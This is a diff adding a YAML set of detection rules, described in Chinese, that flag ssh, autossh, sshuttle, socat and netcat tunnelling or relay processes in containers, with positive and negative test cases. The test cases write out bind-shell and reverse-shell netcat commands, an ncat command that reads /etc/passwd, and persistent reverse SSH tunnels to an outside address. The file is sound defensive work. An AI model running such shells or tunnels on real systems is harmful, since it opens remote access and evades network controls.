@@ -1,0 +1,315 @@
+- id: ssh-reverse-forward
+  version: 1
+  kind: process
+  category: tunnel
+  grade: strong
+  description: ssh 带 -R（含 -R8080:h:80、-NfR 这类写法）或 -o RemoteForward：把容器内的服务经远端主机暴露出去（反向隧道）。镜像自带 ssh，所以这是最常见的“自带工具”穿透。
+  match: procNames(process).exists(n, n == 'ssh') && sshOpts(process).exists(o, o.startsWith('R=') || o.startsWith('o=remoteforward='))
+  detail: 进程 {process.comm}（pid {process.pid}）：ssh 反向转发（{sshOpts(process)}）
+  tests:
+    positive:
+      - process:
+          comm: ssh
+          argv: [ssh, -R, '8080:localhost:80', user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, '-R9000:localhost:22', user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -NfR9000:localhost:22, user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -o, RemoteForward=9000 localhost:22, user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -o, RemoteForward 9000 localhost:22, user@203.0.113.9]
+    negative:
+      - process:
+          comm: ssh
+          argv: [ssh, host]
+      - process:
+          comm: ssh
+          argv: [ssh, -p, '2222', host]
+      - process:
+          comm: ssh
+          argv: [ssh, -i, key, host, ls, -R]
+      - process:
+          comm: scp
+          argv: [scp, -R, a, 'host:b']
+      - process:
+          comm: ssh
+          argv: [ssh, -L, '6006:localhost:6006', host]
+- id: ssh-reverse-forward-persistent
+  version: 1
+  kind: process
+  category: tunnel
+  grade: definite
+  description: ssh -R / RemoteForward 同时带 -N、-f、ServerAliveInterval 或 ExitOnForwardFailure：不打开远程 shell、挂在后台、保活的反向隧道，这是穿透的固定写法。
+  match: procNames(process).exists(n, n == 'ssh') && sshOpts(process).exists(o, o.startsWith('R=') || o.startsWith('o=remoteforward=')) && sshOpts(process).exists(o, o == 'N' || o == 'f' || o.startsWith('o=serveraliveinterval=') || o.startsWith('o=exitonforwardfailure='))
+  detail: 进程 {process.comm}（pid {process.pid}）：后台保活的 ssh 反向隧道（{sshOpts(process)}）
+  tests:
+    positive:
+      - process:
+          comm: ssh
+          argv: [ssh, -N, -R, '2222:localhost:22', user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -NfR2222:localhost:22, user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -o, ServerAliveInterval=30, -R, '2222:localhost:22', user@203.0.113.9]
+    negative:
+      - process:
+          comm: ssh
+          argv: [ssh, -R, '2222:localhost:22', user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -N, host]
+      - process:
+          comm: ssh
+          argv: [ssh, -N, -L, '6006:localhost:6006', host]
+- id: ssh-dynamic-forward
+  version: 1
+  kind: process
+  category: proxy_client
+  grade: strong
+  description: ssh 带 -D（含 -D1080、-ND1080）或 -o DynamicForward：在本机开 SOCKS 代理，把本机流量经远端主机送出。
+  match: procNames(process).exists(n, n == 'ssh') && sshOpts(process).exists(o, o.startsWith('D=') || o.startsWith('o=dynamicforward='))
+  detail: 进程 {process.comm}（pid {process.pid}）：ssh 动态转发 / SOCKS（{sshOpts(process)}）
+  tests:
+    positive:
+      - process:
+          comm: ssh
+          argv: [ssh, -D, '1080', user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -ND1080, user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -o, DynamicForward=1080, user@203.0.113.9]
+    negative:
+      - process:
+          comm: ssh
+          argv: [ssh, host]
+      - process:
+          comm: ssh
+          argv: [ssh, -i, key, host, ls, -D]
+      - process:
+          comm: ssh
+          argv: [ssh, -p, '2222', host]
+- id: ssh-dynamic-forward-persistent
+  version: 1
+  kind: process
+  category: proxy_client
+  grade: definite
+  description: ssh -D / DynamicForward 同时带 -N、-f、ServerAliveInterval 或 ExitOnForwardFailure：后台保活的 SOCKS 代理。
+  match: procNames(process).exists(n, n == 'ssh') && sshOpts(process).exists(o, o.startsWith('D=') || o.startsWith('o=dynamicforward=')) && sshOpts(process).exists(o, o == 'N' || o == 'f' || o.startsWith('o=serveraliveinterval=') || o.startsWith('o=exitonforwardfailure='))
+  detail: 进程 {process.comm}（pid {process.pid}）：后台保活的 ssh SOCKS 代理（{sshOpts(process)}）
+  tests:
+    positive:
+      - process:
+          comm: ssh
+          argv: [ssh, -N, -D, '1080', user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -fND1080, user@203.0.113.9]
+    negative:
+      - process:
+          comm: ssh
+          argv: [ssh, -D, '1080', user@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -N, host]
+- id: ssh-local-forward
+  version: 1
+  kind: process
+  category: tunnel
+  grade: weak
+  description: ssh 带 -L 或 -o LocalForward：把远端服务映射到本机（例如看 TensorBoard），正常使用中很常见，只作弱证据。
+  match: procNames(process).exists(n, n == 'ssh') && sshOpts(process).exists(o, o.startsWith('L=') || o.startsWith('o=localforward='))
+  detail: 进程 {process.comm}（pid {process.pid}）：ssh 本地转发（{sshOpts(process)}）
+  tests:
+    positive:
+      - process:
+          comm: ssh
+          argv: [ssh, -L, '6006:localhost:6006', host]
+      - process:
+          comm: ssh
+          argv: [ssh, -NL6006:localhost:6006, host]
+    negative:
+      - process:
+          comm: ssh
+          argv: [ssh, host]
+      - process:
+          comm: ssh
+          argv: [ssh, -R, '8080:localhost:80', host]
+      - process:
+          comm: ssh
+          argv: [ssh, -i, key, host, ls, -L]
+- id: ssh-tun-device
+  version: 1
+  kind: process
+  category: mesh_vpn
+  grade: strong
+  description: ssh 带 -w（或 -o Tunnel=yes/point-to-point/ethernet）：经 ssh 建立 tun/tap 设备，等于用 ssh 组网。
+  match: procNames(process).exists(n, n == 'ssh') && sshOpts(process).exists(o, o.startsWith('w=') || (o.startsWith('o=tunnel=') && !o.endsWith('=no')))
+  detail: 进程 {process.comm}（pid {process.pid}）：ssh tun 设备隧道（{sshOpts(process)}）
+  tests:
+    positive:
+      - process:
+          comm: ssh
+          argv: [ssh, -w, '0:0', root@203.0.113.9]
+      - process:
+          comm: ssh
+          argv: [ssh, -o, Tunnel=yes, -o, TunnelDevice=0:0, root@203.0.113.9]
+    negative:
+      - process:
+          comm: ssh
+          argv: [ssh, host]
+      - process:
+          comm: ssh
+          argv: [ssh, -o, Tunnel=no, host]
+      - process:
+          comm: ssh
+          argv: [ssh, -i, key, host, ls, -w]
+- id: autossh-name
+  version: 2
+  kind: process
+  category: tunnel
+  grade: strong
+  description: autossh（保活 ssh 隧道的守护程序）带 -R（反向转发）或 -D（SOCKS 动态转发）。只有 -L（把远端服务映射到本机来访问，例如看远端的 tensorboard）不是穿透，不算。
+  match: procNames(process).exists(n, n == 'autossh') && autosshOpts(process).exists(o, o.startsWith('R=') || o.startsWith('D=') || o.startsWith('o=remoteforward=') || o.startsWith('o=dynamicforward='))
+  detail: 进程 {process.comm}（pid {process.pid}）：autossh 保活的反向 / 动态转发隧道（{autosshOpts(process)}）
+  tests:
+    positive:
+      - process:
+          comm: autossh
+          argv: [autossh, -M, '0', -N, -R, '2222:localhost:22', user@203.0.113.9]
+      - process:
+          comm: autossh
+          argv: [autossh, -M0, -f, -N, -D, '1080', user@203.0.113.9]
+      - process:
+          comm: autossh
+          argv: [autossh, -M, '20000', -o, RemoteForward=8080:localhost:80, user@203.0.113.9]
+    negative:
+      - process:
+          comm: ssh
+          argv: [ssh, host]
+      - process:
+          comm: autossh
+          argv: [autossh, -M, '0', -N, -L, '6006:localhost:6006', me@lab]
+      - process:
+          comm: autossh
+          argv: [autossh, -M, '0', -N, -L, '6006:localhost:6006', me@lab, ls, -R]
+- id: sshuttle-name
+  version: 2
+  kind: process
+  category: proxy_client
+  grade: strong
+  description: sshuttle：经 ssh 把本机流量透明转发出去的 VPN 式代理（Python 脚本）。进程名是 sshuttle，或解释器运行的脚本是 sshuttle；参数里出现这个词（pip install sshuttle、vim sshuttle）不算。
+  match: procNames(process).exists(n, n == 'sshuttle') || (process.scriptPath != null && basename(process.scriptPath) == 'sshuttle')
+  detail: 进程 {process.comm}（pid {process.pid}）：sshuttle
+  tests:
+    positive:
+      - process:
+          comm: sshuttle
+          argv: [python3, /usr/bin/sshuttle, -r, 'user@203.0.113.9', 0/0]
+      - process:
+          comm: python3
+          argv: [python3, /usr/local/bin/sshuttle, -r, 'user@203.0.113.9', 10.0.0.0/8]
+          scriptPath: /usr/local/bin/sshuttle
+    negative:
+      - process:
+          comm: ssh
+          argv: [ssh, host]
+      - process:
+          comm: python3
+          argv: [python3, train.py]
+          scriptPath: train.py
+      - process:
+          comm: pip
+          argv: [pip, install, sshuttle]
+      - process:
+          comm: vim
+          argv: [vim, /usr/local/bin/sshuttle]
+- id: socat-listen-connect
+  version: 1
+  kind: process
+  category: tunnel
+  grade: weak
+  description: socat 同时带监听地址（TCP-LISTEN / TCP4-LISTEN / UDP-LISTEN / OPENSSL-LISTEN）和 TCP 或 OPENSSL 连接地址：端口转发 / 中继。内部调试里也常见，只作弱证据。
+  match: procNames(process).exists(n, n == 'socat') && process.argv.exists(a, a.lowerAscii().matches('^(tcp4?|tcp6|udp4?|udp6|openssl)-listen:')) && process.argv.exists(a, a.lowerAscii().matches('^(tcp4?|tcp6|openssl):[^,]+:[0-9]+'))
+  detail: 进程 {process.comm}（pid {process.pid}）：socat 监听加连接（端口中继）
+  tests:
+    positive:
+      - process:
+          comm: socat
+          argv: [socat, 'TCP-LISTEN:8080,fork', 'TCP:203.0.113.9:80']
+      - process:
+          comm: socat
+          argv: [socat, 'TCP4-LISTEN:443,reuseaddr,fork', 'OPENSSL:203.0.113.9:443']
+      - process:
+          comm: socat
+          argv: [socat, 'UDP-LISTEN:5000', 'TCP:203.0.113.9:5000']
+    negative:
+      - process:
+          comm: socat
+          argv: [socat, '-', 'TCP:203.0.113.9:80']
+      - process:
+          comm: socat
+          argv: [socat, 'TCP-LISTEN:8080,fork', 'EXEC:/bin/cat']
+      - process:
+          comm: socat
+          argv: [socat, 'UNIX-LISTEN:/tmp/s', 'TCP:203.0.113.9:80']
+- id: nc-listen-exec
+  version: 1
+  kind: process
+  category: tunnel
+  grade: weak
+  description: nc / ncat / netcat 带 -l（监听）并带 -e / -c（执行程序）或 --exec / --sh-exec：把一个程序绑到网络端口上（反向 / 绑定 shell 或中继）。
+  match: procNames(process).exists(n, n in ['nc', 'ncat', 'netcat', 'nc.openbsd', 'nc.traditional']) && optTokens(process).exists(t, t == 'l' || t == '--listen') && optTokens(process).exists(t, t == 'e' || t == 'c' || t == '--exec' || t == '--sh-exec')
+  detail: 进程 {process.comm}（pid {process.pid}）：nc 监听并执行程序
+  tests:
+    positive:
+      - process:
+          comm: nc
+          argv: [nc, -lvnp, '4444', -e, /bin/sh]
+      - process:
+          comm: ncat
+          argv: [ncat, -l, '4444', --sh-exec, 'cat /etc/passwd']
+      - process:
+          comm: nc
+          argv: [nc, -l, -p, '4444', -c, /bin/sh]
+    negative:
+      - process:
+          comm: nc
+          argv: [nc, -zv, 203.0.113.9, '22']
+      - process:
+          comm: nc
+          argv: [nc, -l, '4444']
+      - process:
+          comm: nc
+          argv: [nc, 203.0.113.9, '4444', -e, /bin/sh]
+- id: nc-pipe-relay
+  version: 1
+  kind: process
+  category: tunnel
+  grade: weak
+  description: shell 命令行里 nc 监听的输出直接接另一个 nc（nc -l … | nc host port）：简易端口中继。
+  match: process.argv.exists(a, ncPipeRelay(a))
+  detail: 进程 {process.comm}（pid {process.pid}）：shell 里的 nc 管道中继
+  tests:
+    positive:
+      - process:
+          comm: sh
+          argv: [sh, -c, 'nc -l -p 8080 | nc 203.0.113.9 80']
+      - process:
+          comm: bash
+          argv: [bash, -c, 'ncat -lk 8080 | ncat 203.0.113.9 80']
+    negative:
+      - process:
+          comm: sh
+          argv: [sh, -c, 'nc -zv 203.0.113.9 22 | tee out.txt']
+      - process:
+          comm: sh
+          argv: [sh, -c, 'cat a | nc 203.0.113.9 80']
